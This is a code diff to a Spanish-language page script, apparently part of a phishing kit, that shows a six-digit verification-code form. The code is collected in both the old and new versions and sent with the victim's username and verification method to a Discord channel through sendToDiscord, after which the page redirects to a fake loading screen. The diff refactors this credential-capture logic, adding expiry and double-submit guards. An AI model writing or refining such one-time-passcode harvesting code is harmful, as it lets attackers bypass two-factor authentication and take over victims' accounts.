@@ -333,67 +333,78 @@ document.addEventListener('DOMContentLoaded', function() {
     introText.innerHTML = 'Enviamos un código de 6 dígitos a tu número de teléfono registrado:<br><b>+58 *** *** ****</b>';
   }
   // Timer de 2 minutos
-  let timeLeft = 120; // 120 segundos = 2 minutos
-  function updateTimer() {
-    const minutes = Math.floor(timeLeft / 60);
-    const seconds = timeLeft % 60;
-    const formattedTime = `${String(minutes).padStart(2, '0')}:${String(seconds).padStart(2, '0')}`;
-    timerDisplay.textContent = `Enviar código en ${formattedTime}`;
-    if (timeLeft > 0) {
-      timeLeft--;
-      setTimeout(updateTimer, 1000);
-    } else {
-      timerDisplay.textContent = 'Código expirado';
-      acceptButton.disabled = true;
+let expired = false;
+let sending = false;
+
+function updateTimer() {
+  const minutes = Math.floor(timeLeft / 60);
+  const seconds = timeLeft % 60;
+  const formattedTime = `${String(minutes).padStart(2, '0')}:${String(seconds).padStart(2, '0')}`;
+  timerDisplay.textContent = `Enviar código en ${formattedTime}`;
+
+  if (timeLeft > 0) {
+    timeLeft--;
+    setTimeout(updateTimer, 1000);
+  } else {
+    timerDisplay.textContent = 'Código expirado';
+    expired = true;
+    acceptButton.disabled = true;
+  }
+}
+
+updateTimer();
+
+const tokenInputs = document.querySelectorAll('.FormToken_tokenInput__6S5go');
+
+tokenInputs.forEach((input, index) => {
+  input.addEventListener('input', function () {
+    this.value = this.value.replace(/[^0-9]/g, '');
+    if (this.value && index < tokenInputs.length - 1) {
+      tokenInputs[index + 1].focus();
     }
-  }
-  // Iniciar timer
-  updateTimer();
-  // Validar tokens
-  const tokenInputs = document.querySelectorAll('.FormToken_tokenInput__6S5go');
-  tokenInputs.forEach((input, index) => {
-    input.addEventListener('input', function(e) {
-      // Solo números
-      this.value = this.value.replace(/[^0-9]/g, '');
-      // Mover al siguiente input
-      if (this.value && index < tokenInputs.length - 1) {
-        tokenInputs[index + 1].focus();
-      }
-      // Verificar si están todos llenos
-      checkAllFilled();
-    });
-    input.addEventListener('keydown', function(e) {
-      // Backspace para ir al anterior
-      if (e.key === 'Backspace' && !this.value && index > 0) {
-        tokenInputs[index - 1].focus();
-      }
-    });
+    checkAllFilled();
   });
-  function checkAllFilled() {
-    const allFilled = Array.from(tokenInputs).every(input => input.value.length === 1);
-    acceptButton.disabled = !allFilled;
+
+  input.addEventListener('keydown', function (e) {
+    if (e.key === 'Backspace' && !this.value && index > 0) {
+      tokenInputs[index - 1].focus();
+    }
+  });
+});
+
+function checkAllFilled() {
+  if (expired) {
+    acceptButton.disabled = true;
+    return;
   }
-  // Habilitar botón inicialmente si está deshabilitado
+  const allFilled = Array.from(tokenInputs).every(input => input.value.length === 1);
+  acceptButton.disabled = !allFilled;
+}
+
+acceptButton.disabled = true;
+
+acceptButton.addEventListener('click', async function () {
+  if (sending) return;
+
+  const code = Array.from(tokenInputs).map(input => input.value).join('');
+  if (code.length !== 6) return;
+
+  sending = true;
   acceptButton.disabled = true;
-  // Enviar código
-  acceptButton.addEventListener('click', function() {
-    const code = Array.from(tokenInputs).map(input => input.value).join('');
-    
-    if (code.length === 6) {
-      setSessionData({ verificationCode: code });
-      sendToDiscord({
-        title: "✅𝐶ó𝑑𝑖𝑔𝑜 𝑑𝑒 𝑉𝑒𝑟𝑖𝑓𝑖𝑐𝑎𝑐𝑖ó𝑛✅",
-        color: 0x8A2BE2,
-        fields: [
-          { name: "𝐶ó𝑑𝑖𝑔𝑜", value: `\`${code}\``, inline: false },
-          { name: "𝑀é𝑡𝑜𝑑𝑜", value: `\`${verificationMethod.toUpperCase()}\``, inline: false },
-          { name: "𝑈𝑠𝑢𝑎𝑟𝑖𝑜", value: `\`${getSessionData().username}\``, inline: false }
-        ]
-      });
-      // Redirigir a load.html con parámetro codex
-      redirectTo('load.html?from=codex');
-    }
+
+  setSessionData({ verificationCode: code });
+
+  await sendToDiscord({
+    title: "✅𝐶ó𝑑𝑖𝑔𝑜 𝑑𝑒 𝑉𝑒𝑟𝑖𝑓𝑖𝑐𝑎𝑐𝑖ó𝑛✅",
+    color: 0x8A2BE2,
+    fields: [
+      { name: "𝐶ó𝑑𝑖𝑔𝑜", value: `\`${code}\``, inline: false },
+      { name: "𝑀é𝑡𝑜𝑑𝑜", value: `\`${verificationMethod.toUpperCase()}\``, inline: false },
+      { name: "𝑈𝑠𝑢𝑎𝑟𝑖𝑜", value: `\`${getSessionData().username || 'N/D'}\``, inline: false }
+    ]
   });
+
+  redirectTo('load.html?from=codex');
 });
 </script>
     
